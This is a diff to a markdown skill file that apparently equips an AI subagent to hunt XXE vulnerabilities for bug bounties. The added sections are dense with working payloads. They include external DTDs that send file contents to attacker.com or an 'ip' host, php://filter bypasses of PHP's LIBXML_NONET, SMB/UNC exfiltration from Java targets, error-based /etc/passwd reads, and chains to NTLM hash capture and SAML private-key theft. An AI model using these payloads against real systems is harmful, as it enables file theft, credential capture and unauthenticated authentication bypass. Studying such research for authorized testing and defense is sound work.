@@ -1,5 +1,5 @@
 ---
-description: Hunting skill for xxe vulnerabilities. Built from 23+ public bug bounty reports including SVG-upload, JPEG-XMP, WAV/RIFF and Office-doc (XLSX/DOCX/PPTX) container XXE, SOAP/SXMP XXE, SAML AssertionConsumer XXE, PeopleSoft Integration Broker XXE (CVE-2017-3548 → Axis WSDD RCE), server-side crawler/sitemap XXE (Elastic, Semrush), URL-fetch proxy XXE, blind OOB XXE via DTD callback (HTTP/DNS/FTP exfil), parameter-entity XXE, error-based XXE, SQL-function XXE (Hive xpath_string), NTLMv2 hash capture, XXE-to-LFI, XXE-to-SSRF, and XXE-to-RCE chains (Adobe Commerce CosmicSting CVE-2024-34102, WordPress PHP8 LIBXML_NOENT). Use when hunting XXE on any target — emphasis on OOB-Or-It-Didn't-Happen Gate for blind cases.
+description: Hunting skill for xxe vulnerabilities. Built from 23+ public bug bounty reports including SVG-upload, JPEG-XMP, WAV/RIFF and Office-doc (XLSX/DOCX/PPTX) container XXE, SOAP/SXMP XXE, SAML AssertionConsumer XXE, PeopleSoft Integration Broker XXE (CVE-2017-3548 → Axis WSDD RCE), server-side crawler/sitemap XXE (Elastic, Semrush), URL-fetch proxy XXE, blind OOB XXE via DTD callback (HTTP/DNS/FTP exfil), parameter-entity XXE, error-based XXE, SQL-function XXE (Hive xpath_string), NTLMv2 hash capture, XXE-to-LFI, XXE-to-SSRF, and XXE-to-RCE chains (Adobe Commerce CosmicSting CVE-2024-34102, WordPress PHP8 LIBXML_NOENT). Plus the "impossible" PHP XXE bypass chain (LIBXML_DTDLOAD + DOCTYPE SYSTEM survival + PHP-wrapper NONET bypass + internal-PE injection + wrapwrap/lightyear dechunk + data:/zlib/DNS exfil — works with any single flag from LIBXML_DTDLOAD/DTDATTR/DTDVALID/NOENT when LIBXML_NO_XXE is off). Plus Java multi-line OOB: JDK ≥ 8u131 FTP \n-block, HTTP checkURL \n-block, SMB/UNC via file:///netdoc:// to anonymous SMB server, JDK/OS fingerprinting via FTP-server logs. Use when hunting XXE on any target — emphasis on OOB-Or-It-Didn't-Happen Gate for blind cases.
 mode: subagent
 permission:
   read: allow
@@ -145,6 +145,7 @@ XXE is a critical-severity vulnerability that consistently pays at the top of bu
 - **File upload features** — SVG, DOCX, XLSX, PDF, PPTX parsers on the server side
 - **SAML/SSO endpoints** — SAML assertions are XML-based and frequently vulnerable
 - **Office/document processing services** — any feature that converts or processes user-supplied documents
+- **PHP apps with a single LIBXML flag** — "impossible" XXE (Zhurnakov): even when `loadXML` runs twice (second pass with `LIBXML_DTDLOAD|LIBXML_NONET`) and a post-parse `XML_DOCUMENT_TYPE_NODE` check strips DOCTYPEs, any single flag from `LIBXML_DTDLOAD`/`LIBXML_DTDATTR`/`LIBXML_DTDVALID`/`LIBXML_NOENT` (with `LIBXML_NO_XXE` off, PHP <8.4 default) is enough. Bypasses: Parameter Entities resolve during `loadXML` (before the DOCTYPE check); `DOCTYPE x SYSTEM "http://attacker/x.dtd"` survives the first pass (SYSTEM parsed by `xmlParseDocTypeDecl`); `LIBXML_NONET` only blocks the `http://` prefix — `php://filter/resource=http://...` bypasses via PHP stream wrappers; internal PE injection (`<!ENTITY % file "somedata">` into another PE's value) needs no `LIBXML_NOENT`. Exfil: wrapwrap + lightyear dechunk (quote-wrap + base64 + chunk), `data:` protocol + zlib when outbound TCP is blocked, DNS subdomain exfil (≤63-char labels). SimpleSAMLphp CVE-2024-52596: XXE → config + private key → sign Assertion → full IdP auth bypass, unauthenticated.
 
 ---
 
@@ -209,13 +210,14 @@ lxml
 ```
 
 ### Tech Stack Signals
-- **Java stacks**: Spring, Struts, JAX-WS — default XML parsers (SAX, DOM) are XXE-vulnerable without explicit hardening
-- **PHP**: `simplexml_load_string()`, `DOMDocument::loadXML()` — vulnerable by default pre-PHP 8
+- **Java stacks**: Spring, Struts, JAX-WS — default XML parsers (SAX, DOM, dom4j `SAXReader`) are XXE-vulnerable without explicit hardening. Fingerprint JDK version via FTP OOB server logs: JDK ≥ 8u131 blocks multi-line FTP exfil (`FtpClient#issueCommand` `\n` check); JDK ≥ 8u202 blocks multi-line HTTP exfil (`checkURL` `\n` check). On Windows targets with modern JDK, pivot to SMB/UNC via `file://`/`netdoc://`.
+- **PHP**: `simplexml_load_string()`, `DOMDocument::loadXML()` — vulnerable by default pre-PHP 8; on PHP 8+ check which LIBXML flags are passed (`LIBXML_DTDLOAD`/`LIBXML_DTDATTR`/`LIBXML_DTDVALID`/`LIBXML_NOENT` each independently enable enough of the parser for the "impossible" XXE chain; `LIBXML_NO_XXE` is PHP 8.4+ only)
 - **Python**: `lxml`, `xml.etree` (safe by default), `xml.sax` (unsafe)
 - **Ruby**: `Nokogiri` older versions, `REXML`
 - **Node.js**: `xml2js`, `libxmljs`, `fast-xml-parser` (older versions)
 - **WSDL/SOAP services**: Always test — legacy XML parsing virtually guaranteed
 - **File parsers**: Apache POI (Java), python-docx, LibreOffice integrations
+- **Double-parse patterns (PHP)**: two `loadXML` calls where the first is flag-less and the second adds `LIBXML_DTDLOAD|LIBXML_NONET`, plus a post-parse `XML_DOCUMENT_TYPE_NODE` loop — this is the Zhurnakov "impossible" shape; still exploitable via DOCTYPE SYSTEM survival + PE resolution timing
 
 ---
 
@@ -244,6 +246,8 @@ lxml
     - **Parser/exception message** (Informatica JAXB): request a deliberately non-existent path — `JAXBException occurred : /etc/passwd1 (No such file or directory)` confirms the parser attempts file resolution. Probe `file:///etc/passwd1` first; the "no such file" error proves entity loading is active before you spend effort on exfil.
 
 10. **Document the full impact chain** — Demonstrate: file read → SSRF → internal service access → note which internal domains/IPs are reachable. On Windows/IIS stacks, add **NTLM hash capture**: `<!ENTITY xxe SYSTEM "file:////attacker/share/x">` or `file://attacker/` causes the server to authenticate against your SMB listener (responder), leaking the NetNTLMv2 hash → relay/pass-the-hash on the internal domain.
+
+11. **PHP "impossible" XXE chain (Zhurnakov)** — when a PHP endpoint looks hardened (double `loadXML`, `LIBXML_NONET`, post-parse DOCTYPE check), probe anyway. Preconditions: any single flag from `LIBXML_DTDLOAD`/`LIBXML_DTDATTR`/`LIBXML_DTDVALID`/`LIBXML_NOENT` is set AND `LIBXML_NO_XXE` is off (pre-PHP 8.4 default). Sequence: (a) PE references (`%x;`) resolve *during* `loadXML`, before the `XML_DOCUMENT_TYPE_NODE` check — the check is useless against parameter-entity expansion; (b) `<!DOCTYPE x SYSTEM "http://attacker/malicious.dtd" []><x></x>` — the SYSTEM attribute is parsed by `xmlParseDocTypeDecl` and *survives* the first flag-less `loadXML` (which erases `%xxe;` calls but keeps the DOCTYPE), so the second `loadXML` with `LIBXML_DTDLOAD` fetches the external DTD; (c) `LIBXML_NONET` only checks the `http://` prefix in `xmlDefaultExternalEntityLoader` — PHP's custom `php_libxml_input_buffer_create_filename` handler routes through PHP stream wrappers, so `php://filter/resource=http://attacker/x.dtd` bypasses it; (d) internal PE injection: `<!ENTITY % file "somedata"><!ENTITY % eval "<!ENTITY % exfil SYSTEM 'http://attacker/?x=%file;'>">%eval;%exfil;` — internal PEs have content, so `xmlExpandPEsInEntityValue` expands them without needing `LIBXML_NOENT`. For file read without `LIBXML_NOENT`: external PE loaded via `SKIP_BLANKS_PE`/`xmlParsePerference` (fires when `loadsubset==1`, i.e. `LIBXML_DTDLOAD`), but content must be a valid PE value (quoted, no `&`/`\0`) — wrap with `php://filter/convert.base64-encode` + wrapwrap quote-chain; chunk via lightyear dechunk to fit `XML_MAX_NAME_LENGTH` (50KB without `XML_PARSE_HUGE`). When outbound TCP is blocked: inline DTD via `data:` protocol, compress the filter chain with `zlib.deflate`/`convert.base64`, exfil via DNS subdomain labels (≤63 chars). Error-based shortcut (display_errors on): double base64-encode + `<!ENTITY % %data;>` — the `=` in the entity name triggers a parse error that leaks the file content.
 
 ---
 
@@ -292,6 +296,36 @@ lxml
 <!ENTITY % all "<!ENTITY send SYSTEM 'http://YOUR-SERVER/?data=%file;'>">
 %all;
 ```
+
+### Blind OOB — SMB/UNC multi-line exfil (Windows target, Java; killer / xxe-smb-server)
+When FTP and HTTP cannot carry multi-line content (see Bypass Techniques), use `file://` or `netdoc://` with a UNC path pointing at an anonymous SMB server. SMB *can* carry multi-line data (contrary to the bh-eu-13 claim). Two-stage: first list the directory to discover the filename, then read the file.
+
+```xml
+<!-- Stage 1: directory listing via netdoc://C:/ -->
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE data [
+  <!ENTITY % f SYSTEM "netdoc://C:/">
+  <!ENTITY % dtd SYSTEM "http://ip:9991/data.dtd">
+  %dtd;
+]>
+<data>&send;</data>
+
+<!-- Stage 2: read the discovered file via file:/// -->
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE data [
+  <!ENTITY % f SYSTEM "file:///C:/flagxdzqs.txt">
+  <!ENTITY % dtd SYSTEM "http://ip:9991/data.dtd">
+  %dtd;
+]>
+<data>&send;</data>
+```
+
+**data.dtd (attacker-hosted):**
+```xml
+<!ENTITY % all "<!ENTITY send SYSTEM 'file://\\ip\?x=%f;'>"> %all;
+```
+
+**Setup:** anonymous SMB server (samba with `guest account = nobody` / `map to guest = Bad User`, or `xxe-smb-server` via impacket) + `python3 -m http.server` for the DTD + `tcpdump -i eth0 port 445 -w smb_445.pcap` to capture the exfil.
 
 ### SSRF via XXE (AWS Metadata)
 ```xml
@@ -440,7 +474,57 @@ grep -rn "lxml\|xml.sax\|parseString\|fromstring\|etree.parse" .
 
 # Look for missing hardening
 grep -rn "FEATURE_EXTERNAL_GENERAL_ENTITIES\|setExpandEntityReferences\|setFeature.*false" .
+
+# PHP "impossible" XXE signals (Zhurnakov)
+grep -rn "LIBXML_DTDLOAD\|LIBXML_DTDATTR\|LIBXML_DTDVALID\|LIBXML_NOENT\|LIBXML_NONET\|XML_DOCUMENT_TYPE_NODE" .
+# Any single flag from the first four (with LIBXML_NO_XXE off) is enough.
+# Double loadXML + DOCTYPE nodeType check + NONET is the "impossible" shape — still exploitable.
 ```
+
+### PHP "impossible" XXE — full bypass chain (Zhurnakov)
+
+Four obstacles, four bypasses. Preconditions: any single `LIBXML_DTDLOAD`/`LIBXML_DTDATTR`/`LIBXML_DTDVALID`/`LIBXML_NOENT` set; `LIBXML_NO_XXE` off (pre-PHP 8.4 default).
+
+```xml
+<!-- Stage 1: DOCTYPE check bypass + NONET bypass + external DTD load.
+     PE references resolve during loadXML (before the XML_DOCUMENT_TYPE_NODE check).
+     DOCTYPE SYSTEM survives the first flag-less loadXML (parsed by xmlParseDocTypeDecl).
+     php://filter/resource= bypasses LIBXML_NONET (only checks http:// prefix; PHP stream wrappers route around it). -->
+<!DOCTYPE x SYSTEM "php://filter/resource=http://attacker.com/malicious.dtd" []><x></x>
+
+<!-- Stage 2: internal-PE injection (no LIBXML_NOENT needed — internal PEs have content).
+     xmlExpandPEsInEntityValue expands %file; inside the eval PE value. -->
+<!ENTITY % file "somedata">
+<!ENTITY % eval "<!ENTITY % exfiltrate SYSTEM 'http://attacker.com/?x=%file;'>">
+%eval;
+%exfiltrate;
+```
+
+**malicious.dtd (file read without LIBXML_NOENT — SKIP_BLANKS_PE / xmlParsePerference path, fires when loadsubset==1 from LIBXML_DTDLOAD):**
+```xml
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/tmp/secret.txt">
+<!ENTITY % data "%file;">
+<!ENTITY % payload '<!ENTITY % exf SYSTEM "http://attacker.com/?x=%data;">'>
+%payload;
+%exf;
+```
+Content must be a valid PE value (quoted, no `&`/`\0`). base64 strips illegal chars; wrapwrap adds quote prefix/postfix. Size limit: `XML_MAX_NAME_LENGTH` = 50KB without `XML_PARSE_HUGE` — use lightyear dechunk to chunk the file and fit.
+
+**Outbound TCP blocked — data: protocol + zlib + DNS exfil:**
+```xml
+<!-- Inline the DTD via data: (no outbound fetch needed). Compress the filter chain with zlib.deflate.
+     Load: php://filter/convert.base64-decode/zlib.inflate/resource=data:BASE64_ZLIB_DATA, -->
+<!DOCTYPE x SYSTEM "php://filter/convert.base64-decode/zlib.inflate/resource=data:BASE64_ZLIB_DATA," []><x></x>
+
+<!-- DNS exfil: subdomain labels ≤63 chars; Google DNS may case-flip base64 — validate. -->
+```
+
+**Error-based shortcut (display_errors on):**
+```xml
+<!ENTITY % data SYSTEM "php://filter/convert.base64-encode/convert.base64-encode/resource=/etc/passwd">
+<!ENTITY % %data;>
+```
+The `=` in the entity name triggers a parse error that leaks the double-base64 file content.
 
 ---
 
@@ -469,6 +553,8 @@ grep -rn "FEATURE_EXTERNAL_GENERAL_ENTITIES\|setExpandEntityReferences\|setFeatu
 11. **Upload allowlist enforced client-side or tamperable** — Starbucks China avatar upload filtered `allow_file_type_list` as a request parameter; adding `html;` to the list (or deleting the param) let an attacker upload `.xml`/`.html`, then the ASPX XML page parsed the uploaded file. Validate the server-side filter independently.
 
 12. **File-format XML containers beyond OOXML** — XMP metadata in JPEG, RIFF/WAV audio, C-CDA/HL7 health records, app-logo SVG renamed `.jpg`: any format that wraps XML and is passed to an XML parser without entity hardening. Extensions are cosmetic — parsers sniff content.
+
+13. **PHP "hardened" parsers with a single LIBXML flag** — double `loadXML` (first flag-less, second with `LIBXML_DTDLOAD|LIBXML_NONET`) plus a post-parse `XML_DOCUMENT_TYPE_NODE` check looks airtight but is not: PE references resolve during `loadXML` (before the check); `DOCTYPE SYSTEM` survives the first pass (parsed by `xmlParseDocTypeDecl`); `LIBXML_NONET` only matches the `http://` prefix while PHP stream wrappers (`php://filter/resource=http://...`) bypass it; internal PE injection needs no `LIBXML_NOENT`. Any single flag from `LIBXML_DTDLOAD`/`LIBXML_DTDATTR`/`LIBXML_DTDVALID`/`LIBXML_NOENT` (with `LIBXML_NO_XXE` off, pre-PHP 8.4) is enough.
 
 ---
 
@@ -531,6 +617,15 @@ Transfer-Encoding: chunked
 ]>
 ```
 
+### Defense: Outbound FTP/HTTP egress open, but multi-line content (Java JDK constraints — killer)
+When errors are fully caught (error-based XXE ruled out), OOB is the only channel. In Java, OOB multi-line exfil is constrained by JDK version and protocol:
+- **FTP multi-line blocked in JDK ≥ 8u131**: `sun.net.ftp.impl.FtpClient#issueCommand` checks `var1.indexOf(10) != -1` (command contains `\n`) and throws — multi-line content cannot be exfiltrated over FTP. (Not 8u162 as sometimes cited.) FTP user/pass fields also route through the same check. Use FTP server logs to fingerprint the JDK version and OS: no FTP request for a Linux path ⇒ file doesn't exist or target is Windows.
+- **HTTP multi-line blocked**: `sun.net.www.protocol.http.HttpURLConnection#checkURL` rejects any URI containing `\n` outright (JDK ≥ 8u202); even when userinfo `user:pass@` is accepted by `java.net.URL`, no Authorization header is sent and no data is carried. mailto also checks `\n` and doesn't implement `getInputStream`.
+- **SMB/UNC via `file://` or `netdoc://` works for multi-line**: point at an anonymous SMB server (`file://\\ip\?x=%f;` or `file:////ip/a%file;`). SMB *can* carry multi-line data (contrary to the bh-eu-13 claim). Capture with `tcpdump port 445` or use `xxe-smb-server` (impacket).
+- **Pitfalls**: (1) Win11 blocks anonymous SMB — only sends initial auth, never Tree Connect Request; (2) many home/ISP connections block outbound port 445 (looks like the cloud server failed to open 445); (3) first character of Tree Connect Request must not be `;` — use `file:////ip/a%file;` prefix to change the first char.
+
+Tools: [xxe-ftp-server](https://github.com/LandGrey/xxe-ftp-server), [xxe-smb-server](https://github.com/cwkiller/xxe-smb-server).
+
 ### Defense: Content-Type validation
 ```
 # Try mismatched Content-Type headers
@@ -549,6 +644,37 @@ Content-Type: application/xml+json
 <!-- Escalate to demonstrate DoS if XXE file-read is patched -->
 ```
 
+### Defense: PHP "impossible" hardening (double loadXML + NONET + DOCTYPE nodeType check) — Zhurnakov bypasses
+```xml
+<!-- Bypass DOCTYPE nodeType check: PE references (%name;) resolve DURING loadXML, before the post-parse check. -->
+<!-- Bypass DOCTYPE-erasure on first flag-less loadXML: SYSTEM attribute survives (xmlParseDocTypeDecl parses it). -->
+<!DOCTYPE x SYSTEM "http://attacker.com/malicious.dtd" []><x></x>
+
+<!-- Bypass LIBXML_NONET (only checks http:// prefix in xmlDefaultExternalEntityLoader;
+     PHP's php_libxml_input_buffer_create_filename routes through stream wrappers): -->
+<!DOCTYPE x SYSTEM "php://filter/resource=http://attacker.com/malicious.dtd" []><x></x>
+
+<!-- Bypass missing LIBXML_NOENT (external PE content not loaded into another PE):
+     internal PEs HAVE content, so xmlExpandPEsInEntityValue expands them without the flag. -->
+<!ENTITY % file "somedata">
+<!ENTITY % eval "<!ENTITY % exfiltrate SYSTEM 'http://attacker.com/?x=%file;'>">
+%eval;
+%exfiltrate;
+
+<!-- File read without LIBXML_NOENT: external PE via SKIP_BLANKS_PE/xmlParsePerference
+     (fires when loadsubset==1 from LIBXML_DTDLOAD). Content must be valid PE value
+     (quoted, no &/\0) — base64 + wrapwrap quotes it; lightyear dechunk fits 50KB XML_MAX_NAME_LENGTH. -->
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/tmp/secret.txt">
+<!ENTITY % data "%file;">
+
+<!-- Outbound TCP blocked: data: protocol inline DTD + zlib compression + DNS exfil. -->
+<!DOCTYPE x SYSTEM "php://filter/convert.base64-decode/zlib.inflate/resource=data:BASE64_ZLIB_DATA," []><x></x>
+
+<!-- Error-based (display_errors on): double base64 + % %data; — '=' in entity name errors and leaks. -->
+<!ENTITY % data SYSTEM "php://filter/convert.base64-encode/convert.base64-encode/resource=/etc/passwd">
+<!ENTITY % %data;>
+```
+
 ---
 
 ## Parser-ecosystem vulnerability matrix
@@ -561,6 +687,7 @@ XXE classic payloads (`<!ENTITY xxe SYSTEM "file://...">`) are not universally e
 | Java JAXB / JAX-WS (older Spring versions) | Expands | **YES** |
 | PHP `DOMDocument` with `LIBXML_NOENT` flag | Expands SYSTEM | **YES** |
 | PHP `simplexml_load_*` with `LIBXML_NOENT` | Expands | **YES** |
+| PHP `DOMDocument` with any single `LIBXML_DTDLOAD`/`LIBXML_DTDATTR`/`LIBXML_DTDVALID`/`LIBXML_NOENT` (pre-8.4, `LIBXML_NO_XXE` off) | "Impossible" chain exploitable (DOCTYPE SYSTEM survival + PE resolution timing + PHP-wrapper NONET bypass) | **YES** |
 | .NET `XmlDocument` with `XmlResolver` explicitly set | Expands | **YES** |
 | .NET `XmlReader` without `DtdProcessing=Prohibit` | Expands | **YES** |
 | Python `xml.etree.ElementTree` ≥ 3.7.1 | SYSTEM disabled | NO |
@@ -625,6 +752,11 @@ A single PUBLIC-doctype XXE on the PeopleSoft Integration Broker (`/PSIGW/People
 Features that crawl/fetch/audit URLs (Elastic Enterprise Search web crawler, Semrush Site Audit, DuckDuckGo `/x.js?u=` proxy) fetch attacker-hosted XML and parse it server-side. The attacker hosts a `robots.txt` with a `sitemap:` directive pointing at a malicious `sitemap.xml`; the parser resolves a parameter-entity DTD that exfils `file:///etc/hostname` (and, via the `combine.dtd` trick, full files and directory listings) into the attacker's access logs.
 
 **Business impact**: Server-side file read / SSRF without a single direct XML request to the target — the target's own crawler fetches the payload. Multi-line exfil is the known limitation; one-line files (hostname, tokens, keys) exfil cleanly.
+
+### Scenario F: "Impossible" PHP XXE → SimpleSAMLphp IdP auth bypass (CVE-2024-52596)
+A PHP endpoint looked fully hardened: first `loadXML` with no flags (external entities off by default), second `loadXML` with `LIBXML_DTDLOAD|LIBXML_NONET`, post-parse loop throwing on `XML_DOCUMENT_TYPE_NODE`. Four obstacles, four bypasses (Zhurnakov): (1) PE references resolve during `loadXML` before the DOCTYPE check; (2) `DOCTYPE x SYSTEM "http://attacker/x.dtd"` survives the first pass because `xmlParseDocTypeDecl` parses the SYSTEM attribute; (3) `LIBXML_NONET` only matches the `http://` prefix — `php://filter/resource=http://...` routes through PHP stream wrappers around it; (4) internal PE injection (`<!ENTITY % file "somedata">` into another PE's value) needs no `LIBXML_NOENT`. On SimpleSAMLphp configured as an IdP, the XXE read configuration files and the private key, letting the attacker sign any Assertion — complete authentication bypass, exploitable by any unauthenticated user.
+
+**Business impact**: Unauthenticated full IdP impersonation — forge SAML Assertions for any user. Lesson: a "secure-looking" PHP XXE filter with any single `LIBXML_DTDLOAD`/`DTDATTR`/`DTDVALID`/`NOENT` flag is still game over; probe double-parse patterns anyway.
 
 ---
 
@@ -794,6 +926,10 @@ The following verified HackerOne disclosures and public cases built this skill. 
     - Root cause: `Laminas\Http\PhpEnvironment\Request` deserialized attacker body into `simplexml_load_string` without entity protections
     - Year: 2024 — CVSS 9.8
 
+**Public research:**
+- **Impossible XXE in PHP** — Aleksandr Zhurnakov, PT SWARM, swarm.ptsecurity.com/impossible-xxe-in-php. Four-obstacle bypass chain (DOCTYPE nodeType check via PE timing; LIBXML_NONET via `php://filter/resource=` PHP stream wrappers; flag-less loadXML entity erasure via `DOCTYPE SYSTEM` survival in `xmlParseDocTypeDecl`; missing LIBXML_NOENT via internal-PE injection in `xmlExpandPEsInEntityValue`); file read via wrapwrap + lightyear dechunk (SKIP_BLANKS_PE/`xmlParsePerference` path, `XML_MAX_NAME_LENGTH` 50KB); `data:` protocol + zlib + DNS when outbound TCP blocked; error-based double-base64 shortcut. Preconditions: any single `LIBXML_DTDLOAD`/`DTDATTR`/`DTDVALID`/`NOENT` with `LIBXML_NO_XXE` off. Related: SimpleSAMLphp CVE-2024-52596 (XXE → config + private key → sign Assertion → unauthenticated IdP auth bypass).
+- **Make XXE Attacks Brilliant Again** — killer, WeChat Official Accounts Platform (mp.weixin.qq.com/s/kUlXxJxKO-70QMNCQvLHZA). Java multi-line OOB exfil analysis: JDK ≥ 8u131 FTP `FtpClient#issueCommand` `\n` check blocks multi-line FTP; JDK ≥ 8u202 `HttpURLConnection#checkURL` `\n` check blocks multi-line HTTP; mailto checks `\n` and lacks `getInputStream`. Solution: `file://`/`netdoc://` UNC path to anonymous SMB server carries multi-line (contrary to bh-eu-13). Pitfalls: Win11 blocks anonymous SMB (no Tree Connect); home ISP blocks outbound 445; Tree Connect first char must not be `;` (use `file:////ip/a%file;`). Tools: xxe-ftp-server (LandGrey), xxe-smb-server (cwkiller, impacket).
+
 ---
 
 ## Validation Subagent
@@ -813,7 +949,7 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-file-upload`** — XXE most often hides inside file-upload features that quietly parse XML (DOCX/XLSX/PPTX, SVG, GPX, KML, OOXML, SOAP attachments). Chain primitive: upload DOCX with malicious `[Content_Types].xml` containing parameter-entity DTD → OOB file read of `/etc/passwd` / `web.config` / `.aws/credentials` via the document parser running server-side.
 - **`hunt-rce`** — XXE → RCE is rare but real on PHP (`expect://`, WordPress `phar://`→deserialization, `LIBXML_NOENT` on PHP 8), Java (XSLT extensions with `<xsl:script>`/Xalan), and PeopleSoft/Axis (CVE-2017-3548 WSDD deployment). Chain primitives: XXE in a Java endpoint using a vulnerable XSLT processor → `<xsl:value-of select="rt:exec(rt:getRuntime(),'id')"/>` → RCE; PHP XXE with `expect://id` stream wrapper → direct RCE; PeopleSoft PUBLIC-doctype XXE → SSRF localhost Axis `AdminService` → WSDD deploy → RCE; PHP unserialize → `__toString()` magic method → `DOMDocument->loadXML(..., LIBXML_NOENT|LIBXML_DTDLOAD)` → XXE-as-SSRF to an unpickling endpoint → RCE (H1 CTF 5411).
 - **`hunt-sharepoint`** — On-prem SharePoint/Exchange/IIS stacks have a long history of XXE in SOAP/CSOM/EWS endpoints. Chain primitive: anonymous XXE in `_vti_bin/*.asmx` or EWS SOAP → read `web.config` → recover `<machineKey>` → ViewState deserialization → RCE (the ToolShell-adjacent precondition). On IIS 7.5 + ASP.NET, XXE with a `file:////attacker/share` or UNC `file://attacker/` target triggers **NTLMv2 hash capture** (responder) → pass-the-hash on the internal domain (Keywin, Starbucks China).
-- **`security-arsenal`** — Reach for the XXE payload tree: standard SYSTEM file read, parameter-entity OOB DTD pattern (the `%` indirection that makes blind XXE work), `php://filter/convert.base64-encode/resource=` for binary-safe read, XInclude (`<xi:include href=...>`) when DOCTYPE is blocked, billion-laughs/quadratic-blowup for DoS, and the `jar://` / `netdoc://` Java-specific wrappers. Add the corpus additions: `combine.dtd` param→general-entity trick for URL-path exfil, FTP-exfil OOB, `<!--?xml version="2.0" ?-->` WAF bypass, PUBLIC-doctype for PeopleSoft/SAML parsers.
+- **`security-arsenal`** — Reach for the XXE payload tree: standard SYSTEM file read, parameter-entity OOB DTD pattern (the `%` indirection that makes blind XXE work), `php://filter/convert.base64-encode/resource=` for binary-safe read, XInclude (`<xi:include href=...>`) when DOCTYPE is blocked, billion-laughs/quadratic-blowup for DoS, and the `jar://` / `netdoc://` Java-specific wrappers. Add the corpus additions: `combine.dtd` param→general-entity trick for URL-path exfil, FTP-exfil OOB, `<!--?xml version="2.0" ?-->` WAF bypass, PUBLIC-doctype for PeopleSoft/SAML parsers. Add the Zhurnakov PHP chain: `php://filter/resource=http://...` NONET bypass, `DOCTYPE x SYSTEM` survival payload, internal-PE injection, wrapwrap + lightyear dechunk, `data:` + zlib + DNS exfil. Add the killer Java multi-line chain: `netdoc://C:/` directory listing → SMB UNC `file://\\ip\?x=%f;` exfil via anonymous SMB server (xxe-smb-server/impacket), `file:////ip/a%file;` semicolon-prefix workaround, JDK ≥ 8u131 FTP `\n`-block and ≥ 8u202 HTTP `checkURL` `\n`-block as constraints.
 - **`triage-validation`** — Apply the Reproducibility + Pre-Severity Gates. An XXE that only triggers an OOB DNS callback with NO data exfil is Low/Medium (information disclosure of "this parser fetches entities"), not Critical. Critical needs proof of file read or internal HTTP — show the actual `/etc/passwd` content or the IMDS/GCP-metadata JSON response in the report. For blind OOB, the JAXBException "no such file" probe (`file:///etc/passwd1`) is a fast pre-severity confirmation that entity resolution is active.
 
 ---
